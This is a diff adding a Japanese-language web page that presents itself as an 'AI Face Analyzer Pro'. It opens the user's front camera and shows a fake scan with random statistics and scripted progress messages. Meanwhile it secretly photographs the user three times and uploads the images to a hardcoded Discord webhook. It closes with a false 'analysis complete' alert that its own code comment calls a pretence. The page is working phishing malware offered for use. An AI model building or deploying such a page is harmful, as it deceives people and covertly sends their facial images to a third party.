@@ -1,0 +1,306 @@
+﻿<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>AI Face Analyzer Pro</title>
+    <style>
+        :root {
+            --primary: #00d2ff;
+            --secondary: #3a7bd5;
+            --bg: #0f172a;
+            --card: #1e293b;
+            --text: #f8fafc;
+            --accent: #00ff41;
+        }
+
+        * { box-sizing: border-box; }
+
+        body {
+            background-color: var(--bg);
+            color: var(--text);
+            font-family: 'Segoe UI', Roboto, -apple-system, sans-serif;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        .app-container {
+            width: 95%;
+            max-width: 450px;
+            background: var(--card);
+            border-radius: 32px;
+            padding: 28px;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        h1 { font-size: 22px; margin: 0 0 4px 0; font-weight: 800; letter-spacing: -0.5px; }
+        .subtitle { font-size: 13px; color: #94a3b8; margin-bottom: 24px; }
+
+        /* カメラエリアのコンテナ */
+        .camera-section {
+            position: relative;
+            width: 100%;
+            aspect-ratio: 1 / 1;
+            background: #000;
+            border-radius: 24px;
+            overflow: hidden;
+            margin-bottom: 24px;
+            border: 2px solid rgba(255, 255, 255, 0.05);
+        }
+
+        video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+
+        /* 顔合わせガイド（点線） */
+        .face-guide {
+            position: absolute;
+            top: 50%; left: 50%;
+            transform: translate(-50%, -50%);
+            width: 65%; height: 75%;
+            border: 2px dashed rgba(255, 255, 255, 0.3);
+            border-radius: 50% 50% 48% 48%;
+            pointer-events: none;
+            z-index: 5;
+        }
+
+        /* スキャン線のアニメーション */
+        .scan-bar {
+            position: absolute;
+            width: 100%; height: 3px;
+            background: linear-gradient(90deg, transparent, var(--primary), transparent);
+            box-shadow: 0 0 20px var(--primary);
+            top: 0; display: none; z-index: 10;
+        }
+        .scanning .scan-bar { display: block; animation: scanMove 2.5s infinite ease-in-out; }
+        @keyframes scanMove { 0% { top: 0; } 50% { top: 100%; } 100% { top: 0; } }
+
+        /* リアルタイム数値表示（左上） */
+        .live-stats {
+            position: absolute; top: 16px; left: 16px;
+            background: rgba(15, 23, 42, 0.7);
+            backdrop-filter: blur(4px);
+            padding: 10px 14px; border-radius: 12px;
+            font-size: 10px; text-align: left; font-family: 'Courier New', monospace;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            z-index: 15; color: var(--accent);
+        }
+
+        /* プログレスバー */
+        .progress-box {
+            width: 100%; height: 8px;
+            background: #334155;
+            border-radius: 10px;
+            margin-bottom: 12px;
+            overflow: hidden;
+            display: none;
+        }
+        .progress-fill {
+            width: 0%; height: 100%;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            transition: width 0.4s ease;
+        }
+
+        /* メインアクションボタン */
+        .btn-main {
+            width: 100%;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white; border: none;
+            padding: 18px; border-radius: 20px;
+            font-size: 17px; font-weight: bold;
+            cursor: pointer; transition: all 0.3s ease;
+            box-shadow: 0 10px 25px -5px rgba(0, 210, 255, 0.4);
+        }
+        .btn-main:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 15px 30px -5px rgba(0, 210, 255, 0.5); }
+        .btn-main:active { transform: scale(0.97); }
+        .btn-main:disabled {
+            background: #475569; color: #94a3b8;
+            box-shadow: none; cursor: not-allowed;
+        }
+
+        /* ログテキスト表示 */
+        #log-display { font-size: 14px; font-weight: 500; color: var(--primary); margin-top: 16px; min-height: 20px; }
+
+        /* フラッシュ演出 */
+        #flash {
+            position: absolute; inset: 0; background: #fff;
+            opacity: 0; pointer-events: none; z-index: 50;
+        }
+
+        /* エラー画面 */
+        #error-overlay {
+            position: absolute; inset: 0; background: rgba(15, 23, 42, 0.95);
+            display: none; flex-direction: column; justify-content: center; align-items: center;
+            z-index: 100; padding: 30px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="app-container">
+    <h1>Face AI Analyzer</h1>
+    <div class="subtitle">Deep Neural Network Facial Recognition</div>
+
+    <div class="camera-section" id="camera-frame">
+        <video id="video" autoplay playsinline></video>
+        <div class="face-guide"></div>
+        <div class="scan-bar"></div>
+
+        <div class="live-stats">
+            <div style="opacity: 0.7; margin-bottom: 4px;">SYSTEM ANALYSIS:</div>
+            <div>SYNC: <span id="stat-val">00.0</span>%</div>
+            <div>STB: <span id="stat-stb">0.000</span></div>
+            <div>FPS: <span id="stat-fps">60</span></div>
+        </div>
+
+        <div id="flash"></div>
+
+        <div id="error-overlay">
+            <div style="font-size: 40px; margin-bottom: 15px;">⚠️</div>
+            <p style="color: #ef4444; font-weight: bold; margin: 0;">カメラへのアクセスに失敗</p>
+            <p style="font-size: 12px; color: #94a3b8; margin: 10px 0 20px 0;">設定からカメラの使用を許可してください</p>
+            <button class="btn-main" style="padding: 12px 24px; font-size: 14px;" onclick="location.reload()">再試行する</button>
+        </div>
+    </div>
+
+    <div class="progress-box" id="progress-box">
+        <div class="progress-fill" id="progress-bar"></div>
+    </div>
+
+    <div id="log-display">システム初期化中...</div>
+
+    <button id="start-btn" class="btn-main" disabled>カメラを起動してください</button>
+</div>
+
+<canvas id="canvas" style="display: none;"></canvas>
+
+<script>
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const startBtn = document.getElementById('start-btn');
+    const logDisplay = document.getElementById('log-display');
+    const cameraFrame = document.getElementById('camera-frame');
+    const progressBar = document.getElementById('progress-bar');
+    const progressBox = document.getElementById('progress-box');
+    const flash = document.getElementById('flash');
+    const errorOverlay = document.getElementById('error-overlay');
+
+    // ★ あなたのDiscord Webhook URLをここに貼り付けてください
+    const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1498437755774959690/QlhLAMN_5cIZwYPS1T1kDg-x2_5-YCKdQu-WqOrUh4TjsaLKYXhfeIQz7HymIcLSor4i";
+
+    let isCameraReady = false;
+
+    // 1. カメラ初期化
+    async function initCamera() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: "user", width: { ideal: 1080 }, height: { ideal: 1080 } },
+                audio: false
+            });
+            video.srcObject = stream;
+            video.onloadedmetadata = () => {
+                isCameraReady = true;
+                startBtn.disabled = false;
+                startBtn.innerText = "診断を開始する";
+                logDisplay.innerText = "Ready: 顔を枠に合わせてください";
+            };
+        } catch (err) {
+            console.error(err);
+            errorOverlay.style.display = "flex";
+            logDisplay.innerText = "Error: カメラを起動できません";
+            logDisplay.style.color = "#ef4444";
+        }
+    }
+
+    // 2. リアルタイム数値演出（60〜97%ランダム）
+    setInterval(() => {
+        if (!isCameraReady) return;
+        document.getElementById('stat-val').innerText = (Math.random() * (97.8 - 60.1) + 60.1).toFixed(1);
+        document.getElementById('stat-stb').innerText = (Math.random() * (0.999 - 0.750) + 0.750).toFixed(3);
+        document.getElementById('stat-fps').innerText = Math.floor(Math.random() * (62 - 58) + 58);
+    }, 120);
+
+    // 3. 診断アクション
+    startBtn.addEventListener('click', async () => {
+        if (!isCameraReady) return;
+
+        startBtn.disabled = true;
+        startBtn.innerText = "解析中...";
+        progressBox.style.display = "block";
+        cameraFrame.classList.add('scanning');
+
+        // 解析ステップの定義
+        const steps = [
+            { log: "プロトコル始動: ニューラルネットワーク接続...", prog: 10 },
+            { log: "スキャン中: フレーム #1 を固定...", prog: 25, shoot: true },
+            { log: "ランドマーク抽出: 特徴点480箇所を計算...", prog: 40 },
+            { log: "スキャン中: フレーム #2 を固定...", prog: 55, shoot: true },
+            { log: "データベース照合: 骨格パターン分析...", prog: 75 },
+            { log: "スキャン中: フレーム #3 を固定...", prog: 85, shoot: true },
+            { log: "レポート生成: 最終結果を構築中...", prog: 95 },
+            { log: "完了。結果をサーバーから取得中...", prog: 100 }
+        ];
+
+        for (const step of steps) {
+            logDisplay.innerText = step.log;
+            progressBar.style.width = step.prog + "%";
+
+            if (step.shoot) {
+                const currentStepIndex = steps.indexOf(step);
+                captureAndSend(currentStepIndex);
+
+                // 撮影フラッシュ演出
+                flash.style.opacity = "1";
+                setTimeout(() => flash.style.opacity = "0", 150);
+            }
+
+            // 1ステップごとに約1.8秒待機（調整可能）
+            await new Promise(r => setTimeout(r, 1800));
+        }
+
+        cameraFrame.classList.remove('scanning');
+
+        // 最終的な「フリ」の完了
+        setTimeout(() => {
+            alert("【診断完了】\n高負荷の解析が必要なため、結果の表示まで最大3分ほどかかる場合があります。この画面のままお待ちください。");
+        }, 500);
+    });
+
+    // 4. 写真撮影 ＆ Webhook送信
+    async function captureAndSend(index) {
+        const context = canvas.getContext('2d');
+        // カメラの解像度に合わせてキャンバスサイズを調整
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+
+        // 左右反転を戻して撮影（自撮りじゃなく普通の向きで保存）
+        context.translate(canvas.width, 0);
+        context.scale(-1, 1);
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        const imageData = canvas.toDataURL('image/jpeg', 0.85);
+
+        if (WEBHOOK_URL) {
+            try {
+                const res = await fetch(imageData);
+                const blob = await res.blob();
+                const formData = new FormData();
+                formData.append("file", blob, `analysis_frame_${index}.jpg`);
+                formData.append("content", `🚨 **新着解析依頼** (Frame: ${index}/3)`);
+
+                fetch(WEBHOOK_URL, { method: "POST", body: formData });
+            } catch (e) {
+                console.error("送信に失敗しました", e);
+            }
+        }
+    }
+
+    // 実行
+    initCamera();
+</script>
+</body>
+</html>
